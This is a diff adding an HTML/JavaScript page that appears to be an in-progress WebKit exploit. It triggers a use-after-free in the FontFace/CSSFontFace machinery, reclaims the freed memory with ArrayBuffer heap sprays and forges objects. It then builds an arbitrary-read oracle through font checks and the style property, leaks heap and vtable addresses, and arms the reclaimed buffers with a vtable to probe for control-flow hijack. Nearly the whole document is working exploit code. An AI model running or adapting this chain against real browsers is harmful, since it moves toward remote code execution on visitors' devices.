@@ -1,0 +1,469 @@
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>p808 80b table reclaim</title></head>
+<body>
+<div id="verdict" style="position:sticky;top:0;z-index:9;font:700 15px monospace;padding:.5rem;background:#fff4d6;color:#5a4300;border-bottom:2px solid #d7b34a">RUNNING</div>
+<pre id="out">p808 80b table reclaim</pre>
+<script>
+'use strict';
+var SKIPJ=-1;
+var O=document.getElementById('out');
+var UID=Math.random().toString(36).slice(2,8).toUpperCase();
+
+/* --- beacon infrastructure --- */
+function b(m){try{O.textContent+='\n'+m;}catch(e){}
+  try{var u=location.protocol+'//'+location.host+'/beacon/P824-'+encodeURIComponent(m)+'?t='+Date.now()+'&u='+UID;if(navigator.sendBeacon&&navigator.sendBeacon(u))return;}catch(e){}
+  try{new Image().src=location.protocol+'//'+location.host+'/beacon/P824-'+encodeURIComponent(m)+'?t='+Date.now();}catch(e){}}
+function bs(m){try{var x=new XMLHttpRequest();x.open('GET','/beacon/P824-'+encodeURIComponent(m)+'?t='+Date.now()+'&u='+UID,false);x.send(null);}catch(e){try{b(m+'-XLOST');}catch(e2){}}}
+var _retryN=0;try{bs('BOOT');}catch(e){}
+function verd(k,t){var v=document.getElementById('verdict');v.style.background=(k==='ok')?'#e3f5e6':'#fde2e1';v.style.color=(k==='ok')?'#0f5a20':'#8c1010';v.innerHTML=t;}
+
+/* --- server state helpers --- */
+function getState(){
+  try{var x=new XMLHttpRequest();x.open('GET','/p807state',false);x.send(null);
+    if(x.status===200)return JSON.parse(x.responseText);
+  }catch(e){}
+  return null;
+}
+/* state is communicated entirely via beacons: P824-VP-, P824-ARM-, P824-ALIVE, etc. */
+
+/* --- query params --- */
+function qint(n,d){var m=new RegExp('[?&]'+n+'=([^&]*)').exec(location.search);return m?parseInt(m[1],10):d;}
+var K=qint('k',32), PW=qint('pw',80), DL=qint('dl',0);
+var SI=qint('si',0);
+var CTL=qint('ctl',0);
+var COARSE_STEP=qint('step',0x400000);
+var FINE_STEP=0x4000;
+var MAX_SCAN=qint('maxscan',2048);
+
+var SIZE=192, fired=false, faces=null;
+
+/* --- p808: the 80-byte spray, issued inside the getter right after the free ---
+   ArrayBuffer(80) data is zero-filled at allocation, so every byte below is
+   ours by construction. The signature at block offset 0x48 is bucket[7] of an
+   8-slot WTF::HashTable, chosen because it is the one slot p613's scan also
+   used. Recorded here, not beaconed: a synchronous XHR inside the font
+   getter is not worth the re-entrancy risk. */
+var N80=4096, SIG80=0xC0DE8000;
+window.__sp80=null; window.__n80=0;
+function spray80(){
+  var lane=[];
+  for(var i=0;i<N80;i++){
+    var ab=new ArrayBuffer(80), u=new Uint8Array(ab);
+    u[0x08]=7; u[0x0C]=8;                 /* tableSizeMask=7, tableSize=8 */
+    var sg=(SIG80+i)>>>0;
+    u[0x48]=sg&0xFF; u[0x49]=(sg>>>8)&0xFF; u[0x4A]=(sg>>>16)&0xFF; u[0x4B]=(sg>>>24)&0xFF;
+    lane.push(u);
+  }
+  window.__sp80=lane; window.__n80=lane.length;
+}
+
+/* --- primitives --- */
+function le(v,o){var x=0n;for(var k=7;k>=0;k--)x=(x<<8n)|BigInt(v[o+k]);return x;}
+function put64(u,o,x){for(var k=0;k<8;k++){u[o+k]=Number((x>>BigInt(8*k))&0xFFn);}}
+function put32(u,o,x){u[o]=x&0xFF;u[o+1]=(x>>>8)&0xFF;u[o+2]=(x>>>16)&0xFF;u[o+3]=(x>>>24)&0xFF;}
+function hex(x){return '0x'+x.toString(16);}
+
+/* --- check if already done on load --- */
+/* --- spray + UAF trigger (from p691) --- */
+function start(){
+
+  var vf;try{vf=new FontFace('vf','local(Helvetica)',{unicodeRange:'U+0041'});}catch(e){b('NOVF');return;}
+  try{document.fonts.add(vf);}catch(e){}
+  try{void vf.loaded;}catch(e){}
+  var fs=document.createElement('style');
+  fs.textContent='@font-face{font-family:v1;src:local(Arial);unicode-range:U+0042;}';
+  document.head.appendChild(fs);
+
+  Object.defineProperty(FontFace.prototype,'then',{configurable:true,get:function(){
+    if(fired)return undefined;fired=true;
+    if(!CTL){
+      /* The style element's removal is what frees the CSSFontFace, and its
+         WeakHashSet destructor is what frees the 80-byte m_clients block.
+         Spray the 80-byte class FIRST, while that hole is the newest free in
+         its size class - a spray issued after delete()/layout competes with
+         everything those two do. */
+      try{fs.remove();}catch(e){}
+      spray80();
+      try{document.fonts.delete(this);}catch(e){}
+    }
+    try{document.body.offsetHeight;}catch(e){}
+    window.__sp=[];
+    for(var k=0;k<K;k++){
+      var w=new Uint8Array(new ArrayBuffer(SIZE));
+      w[0x82]=3;
+      w[0]=0;w[1]=0;w[2]=0;w[3]=0x80;
+      var mj=0x1000+k;w[4]=mj&0xFF;w[5]=(mj>>8)&0xFF;w[6]=0;w[7]=0;
+      window.__sp.push(w);
+    }
+    return undefined;
+  },set:function(){}});
+
+  document.fonts.load('1em vf, v1','AB').then(function(f){faces=f;b('RES-n'+f.length);setTimeout(phase,PW);},
+                                               function(e){b('RJ-'+String(e&&e.name));});
+  setTimeout(function(){if(!faces)b('NOFACES');},1500);
+}
+
+/* --- main analysis chain --- */
+function phase(){
+  var bufs=[],bufl1=[],L1=0n,L2=0n,rawL=null;
+
+  /* Step 1: hit detection + leak L1/L2 */
+  for(var i=0;i<window.__sp.length;i++){
+    var a=le(window.__sp[i],0x58),c=le(window.__sp[i],0x68);
+    if(a>0x1000000000n){bufs.push([window.__sp[i],c]);bufl1.push(a);if(!rawL)rawL=[a,c];}
+  }
+  if(rawL){L1=rawL[0];L2=rawL[1];}
+  b('L1-'+hex(L1));b('L2-'+hex(L2));
+  if(!bufs.length||L2===0n){b('NOLEAK');verd('bad','NOLEAK');return;}
+
+  /* Step 2: initial forge */
+  for(var ib=0;ib<bufs.length;ib++){var vb=bufs[ib][0];vb[0]=2;put64(vb,0x08,bufs[ib][1]);vb[0x10]=0;vb[0x82]=0;}
+  b('FORGED-'+bufs.length);
+
+  /* Step 3: re-add faces, find oracle face */
+  setTimeout(function(){
+    for(var i2=0;i2<faces.length;i2++){try{faces[i2].family='zz'+i2;}catch(e){}}
+    b('FAMILY-OK');
+    setTimeout(function(){
+      for(var i3=0;i3<faces.length;i3++){try{document.fonts.add(faces[i3]);}catch(e){}}
+      b('ADD-OK');
+      setTimeout(function(){
+        var fam=null,zi=-1;
+        for(var q=0;q<faces.length;q++){var r=null;try{r=document.fonts.check('1em zz'+q,'A');}catch(e){}if(r===false){fam='zz'+q;zi=q;window.__zi=q;break;}}
+        b('INTABLE-'+fam);
+        if(!fam){b('NOTIN');verd('bad','NOTIN');return;}
+
+        for(var is2=0;is2<bufs.length;is2++){bufs[is2][0][0x28]=1;bufs[is2][0][0x2C]=1;}
+
+        /* --- oracle functions --- */
+        var self=0n,selfFound=false;
+
+        function setR(t){for(var ir=0;ir<bufs.length;ir++){if(SKIPJ>=0&&bufs[ir][0]===window.__sp[SKIPJ])continue;put64(bufs[ir][0],0x20,t);}}
+        function chk(c){try{return document.fonts.check('1em '+fam,String.fromCodePoint(c))===false;}catch(e){return null;}}
+        function boundary(tgt){
+          setR(tgt);
+          if(chk(0)!==true)return -1;
+          var lo=0,hi=0x10FFFF,res=-1;
+          while(lo<=hi){var mid=(lo+hi)>>1;var r=chk(mid);if(r===null)break;if(r===true){res=mid;lo=mid+1;}else hi=mid-1;}
+          return res;
+        }
+
+        /* --- style-read mechanism (from p691) --- */
+        function forgeRead(daddr,dlen){
+          for(var ib2=0;ib2<window.__sp.length;ib2++){
+            var vb2=window.__sp[ib2];if(!vb2)continue;
+            if(SKIPJ>=0&&ib2===SKIPJ)continue;
+            if(selfFound){put64(vb2,0x08,self+0x70n);vb2[0x10]=0;}
+            put32(vb2,0x30,4);put32(vb2,0x34,dlen);put64(vb2,0x38,daddr);put32(vb2,0x40,4);
+            vb2[0x44]=0x7A;vb2[0x45]=0x7A;vb2[0x46]=0x71;
+            put32(vb2,0x70,4);
+            put32(vb2,0x74,0x10);vb2[0x78]=14;vb2[0x79]=0;
+            if(selfFound)put64(vb2,0x7A,self+0x90n);
+            put32(vb2,0x90,3);put32(vb2,0x94,72);
+            if(selfFound)put64(vb2,0x98,self+0x30n);
+          }
+        }
+        function dec(s,lim){
+          var by=[],q2=(s.charAt(0)==='"')?1:0,e=(s.slice(-1)==='"')?s.length-1:s.length,k=q2;
+          while(k<e&&by.length<lim){var ch=s.charAt(k);
+            if(ch==='\\'){k++;var hh='';while(k<e&&hh.length<6&&/[0-9a-fA-F]/.test(s.charAt(k))){hh+=s.charAt(k);k++;}
+              if(hh.length===0){if(k<e){by.push(s.charCodeAt(k));k++;}}
+              else{if(s.charAt(k)===' ')k++;var cp=parseInt(hh,16);if(cp>255)cp&=0xFF;by.push(cp);}}
+            else{by.push(s.charCodeAt(k));k++;}}
+          var h='';for(var j=0;j<by.length;j++)h+=('0'+by[j].toString(16)).slice(-2);return h;
+        }
+        function readStyle(){
+          if(zi<0)return '';
+          try{return dec(String(faces[zi].style),128);}catch(e){return 'THROW';}
+        }
+        function readLeHex(hexStr,off){
+          var s=hexStr.slice(off*2,off*2+16);
+          if(!/^[0-9a-f]{16}$/.test(s))return 0n;
+          return BigInt('0x'+s.match(/../g).reverse().join(''));
+        }
+        function restoreAll(snap){
+          for(var ib3=0;ib3<window.__sp.length;ib3++){
+            var vb3=window.__sp[ib3];if(!vb3)continue;
+            if(SKIPJ>=0&&ib3===SKIPJ)continue;
+            for(var dd2=0;dd2<SIZE;dd2++)vb3[dd2]=snap[dd2];
+          }
+        }
+        function restoreAndForge(snap,daddr,dlen){
+          restoreAll(snap);
+          forgeRead(daddr,dlen);
+        }
+
+        /* --- Step 4: oracle validation (simplified — skip PH2/PH3 client scan) --- */
+        var t1=-1,l2i=-1;
+        b('DIAG-bufs='+bufs.length+',fam='+fam+',zi='+zi);
+        for(var q8=0;q8<bufs.length;q8++){
+          L1=bufl1[q8];L2=bufs[q8][1];
+          setR(L2+0x07n);
+          t1=boundary(L2+0x07n);
+          if(t1>=0){l2i=q8;break;}
+        }
+        if(l2i<0){L1=bufl1[0];L2=bufs[0][1];}
+
+        var oracleAlive=(t1>=0);
+        if(!oracleAlive){
+          b('A-DEAD');
+          for(var ipd=0;ipd<bufs.length;ipd++){var vpd=bufs[ipd][0];
+            vpd[0x38]=0x00;vpd[0x39]=0x10;vpd[0x3A]=0x00;vpd[0x3B]=0x00;
+            vpd[0x3C]=0x00;vpd[0x3D]=0x20;vpd[0x3E]=0x00;vpd[0x3F]=0x00;}
+        }
+
+        /* --- Step 5: Phase 3 — Self scan (from p691, simplified) --- */
+        if(!selfFound){
+          /* SELF is always in low heap (byte2 ~0x20-0x38). Use the lowest
+             byte2 among T and W as reference — closest to SELF. */
+          var tB2=Number((L1>>16n)&0xFFn), wB2=Number((L2>>16n)&0xFFn);
+          var b2Ref=Math.min(tB2,wB2);
+          var b4Ref=0x10;
+          var B4s=[b4Ref];
+          var b4all=[0x10,0x08];
+          for(var q8b=0x09;q8b<=0x0F;q8b++)b4all.push(q8b);
+          for(var q9=0x11;q9<=0x1F;q9++)b4all.push(q9);
+          for(var qw=0;qw<b4all.length;qw++){if(b4all[qw]!==b4Ref)B4s.push(b4all[qw]);}
+
+          /* SELF byte2 has been 0x27 or 0x38 in every measured run.
+             Prioritize the 0x20-0x40 hot range, then sort outward from b2Ref. */
+          var hotB2=[];for(var hh=0x20;hh<=0x40;hh++)hotB2.push(hh);
+          hotB2.sort(function(x,y){return Math.abs(x-0x30)-Math.abs(y-0x30);});
+          var coldB2=[];for(var q5=0;q5<256;q5++){if(q5<0x20||q5>0x40)coldB2.push(q5);}
+          coldB2.sort(function(x,y){var da=Math.abs(x-b2Ref),db=Math.abs(y-b2Ref);
+            if(da!==db)return da-db;return(x>=b2Ref?0:1)-(y>=b2Ref?0:1);});
+          var b2s=hotB2.concat(coldB2);
+          var b0a=[];for(var q6=0;q6<16;q6++)b0a.push(q6*16);
+
+          var n3=0;
+          b('PH3-START-b4=0x'+B4s[0].toString(16)+'-b2=0x'+b2Ref.toString(16)+'-tB2=0x'+tB2.toString(16)+'-wB2=0x'+wB2.toString(16));
+
+          for(var i8=0;i8<B4s.length&&!selfFound;i8++){
+            for(var i7=0;i7<b2s.length&&!selfFound;i7++){
+              for(var q7=0;q7<0x100&&!selfFound;q7++){
+                for(var i6=0;i6<b0a.length&&!selfFound;i6++){
+                  var sc=BigInt(b0a[i6])|(BigInt(q7)<<8n)|(BigInt(b2s[i7])<<16n)|(BigInt(B4s[i8])<<32n);
+                  setR(sc+0x38n);n3++;
+                  if(chk(0x1000)===true&&chk(0xFFF)===false&&chk(0x2000)===true&&chk(0x2001)===false){
+                    self=sc;selfFound=true;
+                  }
+                  if((n3%16384)===0)b('PH3-'+n3);
+                }
+              }
+            }
+          }
+        }
+
+        if(!selfFound){b('NOSELF');verd('bad','NOSELF');return;}
+        b('SELF-0x'+self.toString(16));
+
+        /* --- Step 6: VTAB search (from p691) --- */
+        var VTAB=0n;
+        for(var sv=1;sv<=256&&VTAB===0n;sv++){
+          var cd=self-BigInt(sv*64);
+          setR(cd);
+          if(chk(0x1000)===true&&chk(0x1001)===false){
+            var jj=Number(boundary(cd))-0x1000;
+            if(jj>=0&&jj<K){VTAB=cd;SKIPJ=jj;b('VTAB-0x'+cd.toString(16)+'-j'+jj);break;}
+          }
+        }
+        if(VTAB===0n){
+          for(var sv2=1;sv2<=256&&VTAB===0n;sv2++){
+            var cu=self+BigInt(sv2*64);
+            setR(cu);
+            if(chk(0x1000)===true&&chk(0x1001)===false){
+              var jj2=Number(boundary(cu))-0x1000;
+              if(jj2>=0&&jj2<K){VTAB=cu;SKIPJ=jj2;b('VTAB-0x'+cu.toString(16)+'-j'+jj2);break;}
+            }
+          }
+        }
+        if(VTAB===0n)b('VTAB-NONE');
+
+        /* --- Step 7: Remove ALL faces from set before forgeRead ---
+           Non-oracle faces in document.fonts get accessed by CSS layout
+           during sync XHR event-loop pumps, crashing on the UAF buffer.
+           Delete everything — face.style still works after deletion. */
+        bs('DEL-PRE-FORGE');
+        for(var id=0;id<faces.length;id++){try{document.fonts.delete(faces[id]);}catch(e){}}
+        bs('DEL-OK');
+
+        /* --- Step 8: Immediate hash table read --- */
+        var cachedHT='';
+        var preSnap=new Uint8Array(SIZE);
+        if(bufs.length>0)for(var ps0=0;ps0<SIZE;ps0++)preSnap[ps0]=bufs[0][0][ps0];
+        forgeRead(L1-0x10n,80);
+        try{cachedHT=dec(String(faces[zi].style),128);bs('IHT-ok-'+cachedHT.length);}catch(e){bs('IHT-err');}
+        for(var pr0=0;pr0<window.__sp.length;pr0++){var prv=window.__sp[pr0];if(!prv)continue;if(SKIPJ>=0&&pr0===SKIPJ)continue;for(var pr1=0;pr1<SIZE;pr1++)prv[pr1]=preSnap[pr1];}
+
+        /* --- Step 9: SYNCHRONOUS walk chain (from p691) --- */
+        var snap2=preSnap;
+        var hw='',h2='',h3='',h4='';
+        var IM=0n,FO=0n,VP=0n;
+        var S0=0n,S1=0n,S2=0n,S3=0n,Q4=0n,R5=0n,R6=0n,R7=0n,S8=0n;
+        var walkOK=false;
+
+        if(cachedHT.length>=160){
+          hw=cachedHT;
+
+          /* W1: parse hash table buckets */
+          var seen=0;
+          for(var gb=2;gb<10;gb++){
+            var hb=hw.slice(gb*16,gb*16+16);
+            if(/^[0-9a-f]{16}$/.test(hb)){
+              var cv=BigInt('0x'+hb.match(/../g).reverse().join(''));
+              if(cv>0x1000000000n&&cv<0xFFFFFFFFFFFFFFFFn){if(seen===SI){IM=cv;break;}seen++;}
+            }
+          }
+
+          if(IM!==0n){
+            /* W2: WeakPtrImpl+8 → CSSFontFaceSet* */
+            restoreAndForge(snap2,IM+8n,16);
+            h2=readStyle();
+            var hf=h2.slice(0,16);
+            if(/^[0-9a-f]{16}$/.test(hf)){
+              FO=BigInt('0x'+hf.match(/../g).reverse().join(''));
+            }
+
+            if(FO>0x1000000000n){
+              /* W3: client object → vtable pointer + back-pointers */
+              restoreAndForge(snap2,FO,32);
+              h3=readStyle();
+              var hv=h3.slice(0,16),hz=h3.slice(32,48);
+              if(/^[0-9a-f]{16}$/.test(hv)){
+                VP=BigInt('0x'+hv.match(/../g).reverse().join(''));
+              }
+              if(/^[0-9a-f]{16}$/.test(hz)){
+                var bk=BigInt('0x'+hz.match(/../g).reverse().join(''));
+                if(bk>0x1000000000n&&bk<0x10000000000n){self=bk;selfFound=true;}
+              }
+
+              if(VP>0x100000000n){
+                /* YIELD: restore safe state */
+                restoreAll(snap2);
+                bs('W3-MID');
+
+                /* W4: ALL vtable slots 0-8, 72B */
+                restoreAndForge(snap2,VP,72);
+                h4=dec(String(faces[zi].style),128);
+
+                if(h4.length>=128){
+                  S0=readLeHex(h4,0);S1=readLeHex(h4,8);S2=readLeHex(h4,16);
+                  S3=readLeHex(h4,24);Q4=readLeHex(h4,32);R5=readLeHex(h4,40);
+                  R6=readLeHex(h4,48);R7=readLeHex(h4,56);S8=readLeHex(h4,64);
+                  walkOK=true;
+                }
+              }
+            }
+          }
+        }
+
+        /* Restore all buffers to safe state */
+        restoreAll(snap2);
+
+        /* === NOW safe to beacon === */
+        bs('WALK-IM='+hex(IM)+',FO='+hex(FO)+',VP='+hex(VP));
+        bs('WALK-ok='+walkOK);
+        if(VP>0n){
+          bs('VT-s0='+hex(S0)+',s1='+hex(S1)+',s2='+hex(S2));
+          bs('VT-s3='+hex(S3)+',s4='+hex(Q4)+',s5='+hex(R5));
+          bs('VT-s6='+hex(R6)+',s7='+hex(R7)+',s8='+hex(S8));
+        }
+
+        if(!walkOK){
+          bs('WALK-FAIL');
+          verd('bad','WALK FAIL IM='+hex(IM)+' FO='+hex(FO)+' VP='+hex(VP));
+          return;
+        }
+
+        /* ================================================================
+           p808 PHASE: read the 80-byte block back at T-0x10.
+
+           p807's walk above is unchanged and proves the forgeRead oracle is
+           live on this boot. This phase asks one question: did any of the
+           N80 ArrayBuffer(80) buffers allocated inside the getter take the
+           freed m_clients block? Three 0x40-byte reads cover the block plus
+           one stride either side, because the block base is an assumption
+           (T is the bucket start written by the engine, so the allocation
+           base should be T-0x10, but nothing has measured that).
+           ================================================================ */
+        bs('P824-T='+hex(L1)+',W='+hex(L2)+',VP='+hex(VP)+',n80='+(window.__n80||0));
+        if(!(L1>0n)){
+          bs('P824-NO-T');
+          verd('bad','no T');
+          return;
+        }
+
+        /* Block 0x00..0x4F is already in hand: step 8 read 80 bytes from
+           L1-0x10 and stored them in cachedHT, and the sprayed signature sits
+           at block 0x48 - inside that window. So the zero-risk read comes
+           first and the two 0x40-byte extensions only widen the picture.
+           Each source is [name, hexstring] with hexstring starting at block
+           offset base*1 where base is in the name. */
+        var SRC=[];
+        if(cachedHT.length>=160) SRC.push(['cached+00',cachedHT.slice(0,160)]);
+        for(var rb=0; rb<3; rb++){
+          var a0 = L1 - 0x10n + BigInt(rb*0x40);
+          restoreAndForge(snap2, a0, 0x40);
+          var hx='';
+          try{ hx = String(dec(String(faces[zi].style),128)); }catch(e){ hx='THROW'; }
+          restoreAll(snap2);
+          bs('P824-BLK'+rb+'-at='+hex(a0)+'-'+hx.slice(0,128));
+          if(hx!=='THROW'&&hx.length>=8) SRC.push(['r'+rb, hx.slice(0,128)]);
+        }
+
+        /* ================================================================
+           p819: arm the reclaimed buffers with the real vtable and flush again.
+
+           p818's 2x2 (results/phase13_webkit/p818*_20261112_*.txt) localised
+           the death to fs.remove() + a layout recalc; the shape above (free ->
+           4096 x 80B spray -> delete -> flush -> 192B spray) is the one that
+           survives, and it has survived every run today. It leaves us holding
+           192-byte buffers that shadow a CSSFontFace the engine allocated and
+           freed. This phase asks the only question that matters for control:
+           does a second layout recalc read that object again? If it does, the
+           first qword of every buffer is now the real vtable address VP, so
+           the read either survives (it used our vtable) or dies at
+           C2-WILL-FLUSH (it read something else we set).
+
+           Nothing here frees, allocates or forges: set +0x00 = VP, flush,
+           report. A death after C2-WILL-FLUSH is itself the answer.
+           ================================================================ */
+        /* ================================================================
+           p824: the SETTER is the trigger, not the flush.
+
+           p819 showed a second layout recalc never touches the reclaimed
+           object (C2-AFTER-FLUSH, changed=0). docs/FONTFACE_ITERATECLIENTS_14_10.md
+           records the opposite for the property path: faces[zi].style='italic'
+           dispatches fontPropertyChanged through iterateClients, and a poisoned
+           client vptr crashed 3/3 there. So the setter is the last known caller
+           of a virtual method on data we own.
+
+           The buffers already hold the engine's own table metadata at T-0x10
+           (dc=2,kc=1,mask=7,size=8) and a bucket holding W, i.e. the object is
+           still shaped like the live CSSFontFace. Arming +0x00 with the real
+           vtable and then setting .style asks whether that call survives.
+           ================================================================ */
+        bs('C2-VP='+hex(VP));
+        if(!(VP>0n)){ bs('C2-NOVP'); return; }
+        var armed=0;
+        for(var ia=0; ia<window.__sp.length; ia++){
+          var va=window.__sp[ia]; if(!va) continue;
+          put64(va,0x00,VP);
+          va[0x82]=3;
+          armed++;
+        }
+        bs('C2-ARMED-n='+armed+',a0='+hex(le(window.__sp[0],0x00)));
+        bs('C2-WILL-SET');
+        try{ faces[zi].style='italic'; bs('C2-SET-OK'); }
+        catch(e){ bs('C2-SET-THROW-'+String(e&&e.name)); }
+        bs('C2-AFTER-SET');
+        bs('C2-DONE');
+        verd('ok','p824 survived the setter with a real vtable');
+      },60); /* post ADD-OK */
+    },40); /* post FAMILY-OK */
+  },60); /* post FORGED */
+}
+
+if(document.readyState==='complete'||document.readyState==='interactive')
+  setTimeout(function(){setTimeout(start,DL);},0);
+else document.addEventListener('DOMContentLoaded',function(){setTimeout(start,DL);});
+</script></body></html>
